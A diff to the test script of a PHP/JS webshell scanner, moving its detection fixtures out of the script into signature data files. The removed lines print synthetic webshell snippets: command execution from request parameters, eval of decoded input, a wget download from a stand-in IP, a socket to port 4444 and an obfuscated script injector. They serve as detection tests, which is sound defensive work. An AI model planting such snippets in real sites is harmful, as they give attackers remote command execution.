@@ -31,11 +31,12 @@
 #             the REPORT FILE names them. It also covers the section 16 checks,
 #             whose patterns are written inline and cannot be extracted.
 #
-#  No malware is stored in this repository. Every fixture below is a minimal
-#  synthetic reproduction: it has the property a pattern looks for and is not a
-#  working shell. They are generated into a temp directory and removed on exit,
-#  so a clone of this repository never carries malware-shaped files that
-#  endpoint antivirus would quarantine.
+#  No malware is stored in this repository. Fixtures live as text blocks in
+#  signatures/*.sig and signatures/_shared/*/*.fixture, never as committed PHP
+#  or JS files. Each is a minimal synthetic reproduction, not a working shell.
+#  They are written only into the temporary test lab and removed on exit.
+#  A signature's detect blocks must match its OWN pattern; clean blocks must
+#  match NONE of the shipped patterns. The scanner remains the source of truth.
 #
 #  Layer 1 runs anywhere with GNU grep. Layer 2 runs the scanner, which needs
 #  Linux and GNU coreutils -- on macOS or under MSYS/Cygwin it either fails on
@@ -50,8 +51,8 @@
 #    exit 0  PASS          every fixture behaved as declared
 #    exit 1  FAIL          a missed shell form, a flagged clean sample, or a
 #                          pattern that does not compile
-#    exit 2  INCONCLUSIVE  the patterns could not be extracted, or the scanner
-#                          could not be exercised here; layer 2 proved nothing
+#    exit 2  INCONCLUSIVE  signature data could not be parsed, patterns could not
+#                          be extracted, or the scanner could not be exercised
 #
 #  IR_TEST_TIMEOUT   seconds to allow the scanner in layer 2 (default 900)
 # =============================================================================
@@ -98,11 +99,10 @@ SIGFILE="$LAB/sig.txt"
 sed -n '/^cat > "\$SIG" <<.PATTERNS.$/,/^PATTERNS$/p' "$SCANNER" \
   | sed '1d;$d' | grep -v '^[[:space:]]*$' > "$SIGFILE"
 
-PAT=()
+PAT=(); NPAT=0
 while IFS= read -r line; do
-  PAT+=("$line")
+  PAT+=("$line"); NPAT=$((NPAT+1))
 done < "$SIGFILE"
-NPAT=${#PAT[@]}
 
 if [ "$NPAT" -eq 0 ]; then
   echo "INCONCLUSIVE -- extracted 0 patterns from $SCANNER."
@@ -130,307 +130,91 @@ M16_NAME=(); M16_PATH=()
 M7_NAME=();  M7_PATH=()
 CL_NAME=();  CL_PATH=()
 
-mal6()  { local f="$MALDIR/$1";   cat > "$f"; M6_NAME+=("$1");  M6_PATH+=("$f"); }
-mal16() { local f="$MALDIR/$1";   cat > "$f"; M16_NAME+=("$1"); M16_PATH+=("$f"); }
-mal7()  { local f="$MALDIR/$1";   cat > "$f"; M7_NAME+=("$1");  M7_PATH+=("$f"); }
-clean() { local f="$CLEANDIR/$1"; cat > "$f"; CL_NAME+=("$1");  CL_PATH+=("$f"); }
-
-# --- must be detected --------------------------------------------------------
-
-mal6 'eval-of-decoder.php' <<'EOF'
-<?php
-$blob = $_COOKIE['k'];
-eval(base64_decode($blob));
-EOF
-
-mal6 'assert-on-superglobal.php' <<'EOF'
-<?php
-assert($_REQUEST['cmd']);
-EOF
-
-mal6 'callback-from-superglobal.php' <<'EOF'
-<?php
-call_user_func($_POST['f'], 'arg');
-EOF
-
-mal6 'command-exec-from-superglobal.php' <<'EOF'
-<?php
-system($_GET['cmd']);
-EOF
-
-mal6 'variable-function-call.php' <<'EOF'
-<?php
-$_POST['fn']($_POST['arg']);
-EOF
-
-mal6 'preg-replace-e-modifier.php' <<'EOF'
-<?php
-preg_replace('/(.*)/e', $_POST['payload'], '');
-EOF
-
-mal6 'long-base64-literal.php' <<'EOF'
-<?php
-$stage = base64_decode('QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVphYmNkZWZnaGlqa2xtbm9wcXJzdHV2d3h5ejAxMjM0NTY3ODlBQkNERUZHSElKS0xNTk9QUVJTVFVWV1hZWmFiY2RlZmdoaWprbG1ub3BxcnN0dXZ3eHl6MDEyMzQ1Njc4OQ==');
-EOF
-
-mal6 'layered-decoders.php' <<'EOF'
-<?php
-// A packed payload carries its blob inline; decoding a variable is also what
-// Drupal core does legitimately, which is why the pattern now wants a literal.
-$stage = gzinflate(base64_decode('S0xMSk5JTUvPyMzKzsnNyy8oLCouKS0rr6isqq6prauvb2hsam5pbWvv6OzqBgA='));
-EOF
-
-mal6 'superglobal-by-name.php' <<'EOF'
-<?php
-$in = ${'_REQUEST'}['id'];
-EOF
-
-mal6 'globals-indirect-call.php' <<'EOF'
-<?php
-$GLOBALS['h']('whoami');
-EOF
-
-mal6 'chr-built-function-name.php' <<'EOF'
-<?php
-$f = chr(115).chr(121).chr(115).chr(116).chr(101).chr(109);
-EOF
-
-mal6 'known-shell-marker.php' <<'EOF'
-<?php
-$default_action = 'FilesMan';
-EOF
-
-mal6 'download-then-run.php' <<'EOF'
-<?php
-shell_exec("wget http://192.0.2.10/x -O /tmp/x");
-EOF
-
-mal6 'upload-to-attacker-path.php' <<'EOF'
-<?php
-move_uploaded_file($_FILES['f']['tmp_name'], $_POST['dest']);
-EOF
-
-mal6 'eval-of-request-body.php' <<'EOF'
-<?php
-eval(file_get_contents('php://input'));
-EOF
-
-mal6 'reverse-shell-port.php' <<'EOF'
-<?php
-$sock = fsockopen('192.0.2.10', 4444);
-EOF
-
-mal6 'mail-relay.php' <<'EOF'
-<?php
-mail($_POST['to'], $_POST['subj'], $_POST['body']);
-EOF
-
-mal6 'str-replace-then-call.php' <<'EOF'
-<?php
-str_replace('x', '', 'evxal')($_POST['c']);
-EOF
-
-mal6 'silence-and-run-forever.php' <<'EOF'
-<?php
-@ini_set('display_errors', 0); @set_time_limit(0);
-EOF
-
-mal6 'eval-after-closing-tag.php' <<'EOF'
-<?php
-eval("?>" . gzuncompress(base64_decode($blob)));
-EOF
-
-mal6 'backtick-from-superglobal.php' <<'EOF'
-<?php
-echo `{$_GET['c']}`;
-EOF
-
-mal6 'upload-keeps-client-name.php' <<'EOF'
-<?php
-move_uploaded_file($_FILES['f']['tmp_name'], 'up/' . $_FILES['f']['name']);
-EOF
-
-# --- section 7 shapes: split across statements, no single line is enough -----
-mal7 'two-step-command.php' <<'EOF'
-<?php
-$c = isset($_POST['c']) ? $_POST['c'] : '';
-echo shell_exec($c);
-EOF
-
-mal7 'two-step-backtick.php' <<'EOF'
-<?php
-$cmd = trim($_REQUEST['x']);
-$out = `$cmd`;
-EOF
-
-# --- section 16 shapes: no PHP shell keyword appears at all ------------------
-# These are why section 16 exists. The payload is client-side, so every one of
-# the patterns above is looking in the wrong language.
-
-mal16 'xor-script-injector.php' <<'EOF'
-<?php ?>
-<script>
-var _k = atob("a2V5"), _d = atob("ZGF0YQ=="), _s = "";
-for (var _i = 0; _i < _d.length; _i++) {
-  _s += String.fromCharCode(_d.charCodeAt(_i) ^ _k.charCodeAt(_i % 4));
+[ -r "$HERE/tools/lib-signatures.sh" ] || {
+  echo "INCONCLUSIVE -- $HERE/tools/lib-signatures.sh: cannot read parser"; exit 2;
 }
-var _el = document.createElement("script");
-_el.textContent = _s;
-document.documentElement.appendChild(_el);
-</script>
-EOF
+# shellcheck source=tools/lib-signatures.sh
+. "$HERE/tools/lib-signatures.sh"
+sig_collect "$HERE/signatures" || { echo 'INCONCLUSIVE -- signature data could not be loaded (see file above).'; exit 2; }
 
-mal16 'builtin-name-obfuscation.js' <<'EOF'
-var _a = RegExp.name[0] + Array.name[1] + Boolean.name[2];
-EOF
+NM6=0; NM16=0; NM7=0; NCL=0; NSIG=0
+S_ID=(); S_FILE=(); S_PATTERN=(); S_DET=(); S_NDET=(); S_FP=(); S_NCL=()
+M6_OWNER=(); CL_OWNER=(); CL_SOURCE=()
 
-# --- must NOT be detected ----------------------------------------------------
-# Every one of these is a construct that a slightly greedier pattern would flag.
-
-clean 'compiled-template-eval.php' <<'EOF'
-<?php
-// A template engine evaluating its own compiled output: eval, but no input.
-eval($compiled_template);
-EOF
-
-clean 'wp-sanitize-post.php' <<'EOF'
-<?php
-$name = sanitize_text_field( wp_unslash( $_POST['name'] ) );
-EOF
-
-clean 'wp-array-map-post.php' <<'EOF'
-<?php
-$clean = array_map( 'sanitize_text_field', wp_unslash( $_POST ) );
-EOF
-
-clean 'slug-preg-replace.php' <<'EOF'
-<?php
-$slug = preg_replace( '/[^a-z0-9-]/', '', strtolower( $title ) );
-EOF
-
-clean 'chr-line-ending.php' <<'EOF'
-<?php
-$eol = chr(13) . chr(10);
-EOF
-
-clean 'wp-globals-query.php' <<'EOF'
-<?php
-$posts = $GLOBALS['wp_query']->posts;
-EOF
-
-clean 'wp-mail-send.php' <<'EOF'
-<?php
-wp_mail( $to, $subject, $message );
-EOF
-
-clean 'template-str-replace.php' <<'EOF'
-<?php
-echo str_replace( '%name%', $name, $template );
-EOF
-
-clean 'import-script-prelude.php' <<'EOF'
-<?php
-// The same two calls a bulk importer makes -- on separate lines, which is what
-// separates a long-running admin job from a shell settling in.
-ini_set( 'display_errors', 0 );
-set_time_limit( 300 );
-EOF
-
-clean 'smtp-socket.php' <<'EOF'
-<?php
-$fp = fsockopen( 'mail.example.com', 587, $errno, $errstr, 10 );
-EOF
-
-clean 'upload-handler.php' <<'EOF'
-<?php
-move_uploaded_file( $_FILES['file']['tmp_name'], $upload_dir . '/' . $safe_name );
-EOF
-
-clean 'rest-json-body.php' <<'EOF'
-<?php
-$payload = json_decode( file_get_contents( 'php://input' ), true );
-EOF
-
-clean 'deploy-git-revision.php' <<'EOF'
-<?php
-$rev = shell_exec( '/usr/bin/git rev-parse HEAD' );
-EOF
-
-clean 'inline-icon-data-uri.php' <<'EOF'
-<?php
-// A legitimately embedded asset: a long base64 run that is never decoded by
-// PHP. Section 17 measures runs like this by length; section 6 must not.
-$icon = 'data:image/png;base64,QUJDREVGR0hJSktMTU5PUFFSU1RVVldYWVphYmNkZWZnaGlqa2xtbm9wcXJzdHV2d3h5ejAxMjM0NTY3ODlBQkNERUZHSElKS0xNTk9QUVJTVFVWV1hZWmFiY2RlZmdoaWprbG1ub3BxcnN0dXZ3eHl6MDEyMzQ1Njc4OQ==';
-EOF
-
-clean 'callback-dispatch.php' <<'EOF'
-<?php
-$value = call_user_func( $callback, $args );
-EOF
-
-clean 'is-email-check.php' <<'EOF'
-<?php
-// WordPress network.php: is_email() is not mail().
-$admin_email = is_email( $_POST['email'] ) ? wp_unslash( $_POST['email'] ) : '';
-EOF
-
-clean 'private-and-pdo-exec.php' <<'EOF'
-<?php
-// WordPress class-ftp.php and any PDO code: a method called exec is not exec().
-$this->_exec($cmd . ' 2>&1', $out);
-$pdo->exec($sql . ';');
-EOF
-
-clean 'preg-replace-quoted-path.php' <<'EOF'
-<?php
-// UpdraftPlus: '/files"' is a path in a pattern, not a closing delimiter and /e.
-$line = preg_replace('/files"/', '"', $line);
-EOF
-
-clean 'cast-in-call-args.php' <<'EOF'
-<?php
-// Jetpack: a cast inside the arguments is not a call on the result.
-$name = str_replace( 'field-', '', (string) ( $block['name'] ?? '' ) );
-EOF
-
-clean 'png-header-bytes.php' <<'EOF'
-<?php
-// Drupal test: the PNG signature built byte by byte -- not letters of a name.
-$png = chr(137) . chr(80) . chr(78) . chr(71) . chr(13) . chr(10) . chr(26) . chr(10);
-EOF
-
-clean 'timezone-helper.php' <<'EOF'
-<?php
-// "ZoneH" in a class name and "zone-h" in a CSS class are not the defacement archive.
-$h = new TimeZoneHelper();
-echo '<h2 class="shipping-zone-heading">';
-EOF
-
-clean 'decode-compressed-arg.php' <<'EOF'
-<?php
-// Drupal UrlHelper: decompressing a decoded argument, no embedded blob.
-$return = @gzuncompress(base64_decode(str_replace(['-', '_'], ['+', '/'], $compressed)));
-EOF
-
-clean 'markdown-comment-superglobal.php' <<'EOF'
-<?php
-// Read the page argument: `$_GET['page']` is reliable this early. See `$_POST`.
-$page = isset( $_GET['page'] ) ? sanitize_key( $_GET['page'] ) : '';
-EOF
-
-clean 'jquery-domeval.js' <<'EOF'
-function DOMEval( code, node, doc ) {
-	doc = doc || document;
-	var script = doc.createElement( "script" );
-	script.text = code;
-	doc.head.appendChild( script ).parentNode.removeChild( script );
+# One basename per destination prevents silent overwrites, including shared
+# fixtures. The parser already rejects directories and path traversal.
+load_fixture() {
+  local group="$1" name="$2" text="$3" source="$4" owner="$5" f
+  f="$MALDIR/$name"; [ "$group" = clean ] && f="$CLEANDIR/$name"
+  [ ! -e "$f" ] || { echo "INCONCLUSIVE -- $source: duplicate fixture filename: $name"; exit 2; }
+  printf '%s' "$text" > "$f" || { echo "INCONCLUSIVE -- $source: cannot write fixture $name"; exit 2; }
+  case "$group" in
+    section6) M6_NAME+=("$name"); M6_PATH+=("$f"); M6_OWNER+=("$owner"); NM6=$((NM6+1)) ;;
+    section7) M7_NAME+=("$name"); M7_PATH+=("$f"); NM7=$((NM7+1)) ;;
+    section16) M16_NAME+=("$name"); M16_PATH+=("$f"); NM16=$((NM16+1)) ;;
+    clean) CL_NAME+=("$name"); CL_PATH+=("$f"); CL_OWNER+=("$owner"); CL_SOURCE+=("$source"); NCL=$((NCL+1)) ;;
+  esac
 }
-EOF
 
-NM6=${#M6_NAME[@]}
-NM16=${#M16_NAME[@]}
-NM7=${#M7_NAME[@]}
-NCL=${#CL_NAME[@]}
+for file in "${SIGNATURE_FILES[@]+"${SIGNATURE_FILES[@]}"}"; do
+  sig_read "$file" sig || { echo "INCONCLUSIVE -- $file: cannot parse signature"; exit 2; }
+  [ "$SIG_STATUS" = retired ] && continue
+  S_ID+=("$SIG_ID"); S_FILE+=("$file"); S_PATTERN+=("$SIG_PATTERN")
+  S_DET+=(0); S_NDET+=(0); S_FP+=(0); S_NCL+=(0)
+  b=0
+  while [ "$b" -lt "$BLOCK_COUNT" ]; do
+    group=section6
+    if [ "${BLOCK_KIND[$b]}" = clean ]; then
+      group=clean; S_NCL[$NSIG]=$(( ${S_NCL[$NSIG]} + 1 ))
+    else
+      S_NDET[$NSIG]=$(( ${S_NDET[$NSIG]} + 1 ))
+    fi
+    load_fixture "$group" "${BLOCK_NAME[$b]}" "${BLOCK_TEXT[$b]}" "$file" "$NSIG"
+    b=$((b+1))
+  done
+  NSIG=$((NSIG+1))
+done
+s=0
+while [ "$s" -lt "$SHARED_COUNT" ]; do
+  file=${SHARED_FILES[$s]}; group=${SHARED_KINDS[$s]}
+  kind=detect; [ "$group" = clean ] && kind=clean
+  sig_read "$file" "$kind" || { echo "INCONCLUSIVE -- $file: cannot parse shared fixtures"; exit 2; }
+  b=0
+  while [ "$b" -lt "$BLOCK_COUNT" ]; do
+    load_fixture "$group" "${BLOCK_NAME[$b]}" "${BLOCK_TEXT[$b]}" "$file" -1
+    b=$((b+1))
+  done
+  s=$((s+1))
+done
+
+# The shipped set still comes exclusively from the scanner. Data files declare
+# an independent contract, so an unbuilt change or an accidentally reassigned
+# fixture fails even when some OTHER shipped pattern happens to match it.
+s=0
+while [ "$s" -lt "$NSIG" ]; do
+  present=0; j=0
+  while [ "$j" -lt "$NPAT" ]; do
+    [ "${S_PATTERN[$s]}" != "${PAT[$j]}" ] || present=1
+    j=$((j+1))
+  done
+  if [ "$present" -eq 0 ]; then
+    FAIL=1
+    echo "  UNBUILT ${S_FILE[$s]}: pattern not in scanner set (fixtures belong to ${S_ID[$s]})"
+  fi
+  s=$((s+1))
+done
+i=0
+while [ "$i" -lt "$NM6" ]; do
+  s=${M6_OWNER[$i]}
+  if grep -qE -e "${S_PATTERN[$s]}" "${M6_PATH[$i]}" 2>"$LAB/greperr"; then
+    S_DET[$s]=$(( ${S_DET[$s]} + 1 ))
+  else
+    FAIL=1
+    echo "  OWN MISS ${S_FILE[$s]}: ${M6_NAME[$i]} is not matched by its own pattern"
+    [ ! -s "$LAB/greperr" ] || cat "$LAB/greperr"
+  fi
+  i=$((i+1))
+done
 
 # -----------------------------------------------------------------------------
 #  LAYER 1a -- every pattern must compile
@@ -510,7 +294,7 @@ while [ "$i" -lt "$NCL" ]; do
     if grep -qE -e "${PAT[$j]}" "$f" 2>/dev/null; then
       if [ "$flagged" = "0" ]; then
         NFP=$((NFP+1)); FAIL=1
-        echo "  FLAGGED $n -- legitimate code matched by:"
+        echo "  FLAGGED $n (${CL_SOURCE[$i]}) -- legitimate code matched by:"
       fi
       flagged=1
       echo "          pattern $((j+1)): ${PAT[$j]}"
@@ -518,11 +302,25 @@ while [ "$i" -lt "$NCL" ]; do
     fi
     j=$((j+1))
   done
+  s=${CL_OWNER[$i]}
+  if [ "$flagged" -eq 1 ] && [ "$s" -ge 0 ]; then
+    S_FP[$s]=$(( ${S_FP[$s]} + 1 ))
+  fi
   [ "$flagged" = "0" ] && [ "$VERBOSE" = "1" ] && echo "  ok      $n"
   i=$((i+1))
 done
 echo "  false positives $NFP/$NCL"
 echo
+
+if [ "$VERBOSE" = 1 ]; then
+  s=0
+  while [ "$s" -lt "$NSIG" ]; do
+    printf '%s  detect %s/%s  clean %s/%s flagged\n' "${S_ID[$s]}" \
+      "${S_DET[$s]}" "${S_NDET[$s]}" "${S_FP[$s]}" "${S_NCL[$s]}"
+    s=$((s+1))
+  done
+  echo
+fi
 
 # -----------------------------------------------------------------------------
 #  LAYER 1d -- coverage: a pattern no fixture exercises is untested
@@ -538,7 +336,7 @@ while [ "$j" -lt "$NPAT" ]; do
     if [ "$NUNCOVERED" = "0" ]; then
       echo "-- coverage --"
       echo "  WARNING: patterns no fixture exercises. Nothing here is proven to"
-      echo "  work; add a minimal synthetic reproduction to this script."
+      echo "  work; add a minimal synthetic reproduction in signatures/."
     fi
     NUNCOVERED=$((NUNCOVERED+1))
     echo "          pattern $((j+1)): ${PAT[$j]}"
